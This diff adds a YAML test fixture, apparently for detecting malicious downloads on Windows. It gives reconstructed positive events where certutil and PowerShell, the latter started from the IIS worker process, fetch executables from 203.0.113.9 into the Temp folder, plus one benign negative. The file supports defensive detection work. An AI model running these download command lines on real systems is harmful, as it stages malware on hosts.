@@ -1,0 +1,22 @@
+evidence:
+  - 'The download paths are /sys/iis.exe and /sys/sihosts.exe'
+positives:
+  - name: loader with certutil
+    origin: reconstructed
+    event:
+      Image: 'C:\Windows\System32\certutil.exe'
+      ParentImage: 'C:\Windows\System32\cmd.exe'
+      CommandLine: 'certutil -urlcache -split -f http://203.0.113.9/sys/iis.exe C:\Windows\Temp\iis.exe'
+  - name: worm with PowerShell
+    origin: reconstructed
+    event:
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      ParentImage: 'C:\Windows\System32\inetsrv\w3wp.exe'
+      CommandLine: 'powershell -c iwr http://203.0.113.9/sys/sihosts.exe -OutFile C:\Windows\Temp\sihosts.exe'
+negatives:
+  - name: another download
+    origin: synthetic
+    event:
+      Image: 'C:\Windows\System32\certutil.exe'
+      ParentImage: 'C:\Windows\System32\cmd.exe'
+      CommandLine: 'certutil -urlcache -split -f https://updates.example.com/tools/agent.exe agent.exe'
